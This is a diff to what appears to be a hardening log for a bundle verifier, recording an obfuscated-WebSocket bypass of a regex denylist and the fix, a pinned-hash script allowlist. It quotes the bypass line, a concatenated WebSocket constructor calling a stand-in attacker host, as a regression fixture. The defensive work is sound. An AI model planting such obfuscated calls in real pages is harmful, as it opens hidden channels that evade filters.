@@ -160,3 +160,17 @@ Added self-test fixtures: duplicate `http-equiv` attributes, escaped CSS `url()`
 - No package install/execution, extraction, network, GitHub Actions, runtime activation, credentials, billing, or Production action.
 
 `SVG_PRESENTATION_CSS=RED_REPRODUCED_THEN_REJECTED|SOURCE_BLOB=b66c72873690da8904242d50fc32cfce36b7f71e|PY_COMPILE=PASS|SELF_TEST=40_OF_40|INLINE_JS_STATIC_REVIEW=OPEN|R05=OPEN|HYPERFRAMES=DEFAULT_DENY|TIGERIQ_EXECUTABLE=false|DONE=false`
+
+
+## Pinned inline player-script hardening — 2026-12-02
+
+- RED reproduction against the exact post-PR-5898 main verifier: an inline script using `new globalThis["Web"+"Socket"]("wss://attacker.invalid/socket")` bypassed the regex denylist and the valid synthetic archive was accepted.
+- Root cause: regex token denylisting cannot prove arbitrary JavaScript inert; identifiers can be assembled dynamically and WebSocket uses the `wss:` scheme.
+- Fix: remove arbitrary inline-script acceptance. The verifier now accepts exactly one inline script whose SHA-256 equals the pinned local scene-selector script digest `2452c098fcc268bcc994a22fbf14f472a8bec0781b07b9938e03d9155262f3b4`. The allowlisted script selects only one of three literal local scene files after numeric range validation. Any additional, modified, or unknown inline script fails closed.
+- Added regression fixture `inline_obfuscated_websocket`; updated positive and existing adversarial fixtures to use the exact allowlisted selector.
+- Exact patched source blob: `0f57907e9854799e435268680b818d559583b6bd`; matches local bytes.
+- Python 3.13.5 `py_compile PASS`; full self-test `41/41 PASS`; positive synthetic fixture accepted and obfuscated WebSocket fixture rejected.
+- Compatibility boundary: the actual historical delivered ZIP is not available in this session. Its HTML must match the pinned script exactly to pass; if it differs, it will be rejected until the intended player script is independently reviewed and pinned. No actual bundle acceptance is claimed.
+- No arbitrary JavaScript execution, browser runtime, package install/execution, extraction, network, Actions, credentials, billing, or Production action.
+
+`INLINE_JS=EXACT_HASH_ALLOWLIST|OBFUSCATED_WEBSOCKET=REJECTED|SOURCE_BLOB=0f57907e9854799e435268680b818d559583b6bd|PY_COMPILE=PASS|SELF_TEST=41_OF_41|ACTUAL_BUNDLE_REPLAY=NOT_RUN|R05=OPEN|HYPERFRAMES=DEFAULT_DENY|TIGERIQ_EXECUTABLE=false|DONE=false`
